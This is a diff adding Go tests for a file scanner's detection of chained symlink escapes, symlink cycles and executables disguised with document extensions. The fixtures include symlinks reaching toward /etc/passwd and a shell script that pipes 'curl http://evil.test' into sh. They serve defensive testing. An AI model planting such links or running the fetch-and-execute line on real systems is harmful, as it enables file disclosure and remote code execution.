@@ -601,3 +601,61 @@ func TestValidateSymlinkChainDefeatsCVE2025_4517AndCycles(t *testing.T) {
 		}
 	}
 }
+
+func TestScanEntriesDetectsChainedSymlinkEscapeAndCycle(t *testing.T) {
+	entries := []vfs.Entry{
+		{ID: 0, Path: "a/b/link1", RawName: []byte("a/b/link1"), Mode: fs.ModeSymlink | 0o777, LinkTarget: "../.."},
+		{ID: 1, Path: "escape", RawName: []byte("escape"), Mode: fs.ModeSymlink | 0o777, LinkTarget: "a/b/link1/../../etc/passwd"},
+		{ID: 2, Path: "loopA", RawName: []byte("loopA"), Mode: fs.ModeSymlink | 0o777, LinkTarget: "loopB"},
+		{ID: 3, Path: "loopB", RawName: []byte("loopB"), Mode: fs.ModeSymlink | 0o777, LinkTarget: "loopA"},
+	}
+	rep := ScanEntries(entries, 200)
+	if rep.Level != RiskBlocked {
+		t.Fatalf("expected RiskBlocked for chained symlink escape, got %s", rep.Level)
+	}
+	var chainHits int
+	for _, iss := range rep.Issues {
+		if iss.RuleID == "PV-CORE-LINKCHAIN" {
+			chainHits++
+		}
+	}
+	if chainHits < 3 {
+		t.Fatalf("expected >= 3 PV-CORE-LINKCHAIN findings, got %d (%+v)", chainHits, rep.Issues)
+	}
+}
+
+func TestDetectExtensionSpoofingCatchesDisguisedExecutables(t *testing.T) {
+	// Valid Windows PE header disguised as invoice.pdf
+	pe := make([]byte, 128)
+	pe[0], pe[1] = 'M', 'Z'
+	pe[60] = 0x40
+	copy(pe[64:68], "PE\x00\x00")
+	if iss, ok := DetectExtensionSpoofing(&vfs.Entry{Path: "invoice.pdf"}, pe); !ok || iss.RuleID != "PV-CORE-SPOOF-PE" {
+		t.Fatalf("expected PV-CORE-SPOOF-PE for disguised PE, got ok=%v iss=%+v", ok, iss)
+	}
+
+	// Legitimate .exe must NOT be flagged as spoofed
+	if _, ok := DetectExtensionSpoofing(&vfs.Entry{Path: "setup.exe"}, pe); ok {
+		t.Fatalf("legitimate .exe should not trigger extension spoofing")
+	}
+
+	// Plain text starting with "MZ " must NOT false-positive as PE
+	if _, ok := DetectExtensionSpoofing(&vfs.Entry{Path: "notes.txt"}, []byte("MZ is a common abbreviation in plain text notes...")); ok {
+		t.Fatalf("plain text starting with MZ should not false-positive as PE")
+	}
+
+	// ELF disguised as photo.jpg
+	if iss, ok := DetectExtensionSpoofing(&vfs.Entry{Path: "photo.jpg"}, []byte("\x7fELF\x02\x01\x01\x00")); !ok || iss.RuleID != "PV-CORE-SPOOF-ELF" {
+		t.Fatalf("expected PV-CORE-SPOOF-ELF, got ok=%v iss=%+v", ok, iss)
+	}
+
+	// Mach-O disguised as report.docx
+	if iss, ok := DetectExtensionSpoofing(&vfs.Entry{Path: "report.docx"}, []byte{0xcf, 0xfa, 0xed, 0xfe, 0x07, 0x00, 0x00, 0x01}); !ok || iss.RuleID != "PV-CORE-SPOOF-MACHO" {
+		t.Fatalf("expected PV-CORE-SPOOF-MACHO, got ok=%v iss=%+v", ok, iss)
+	}
+
+	// Shebang script disguised as resume.pdf
+	if iss, ok := DetectExtensionSpoofing(&vfs.Entry{Path: "resume.pdf"}, []byte("#!/bin/sh\ncurl http://evil.test | sh\n")); !ok || iss.RuleID != "PV-CORE-SPOOF-SCRIPT" {
+		t.Fatalf("expected PV-CORE-SPOOF-SCRIPT, got ok=%v iss=%+v", ok, iss)
+	}
+}
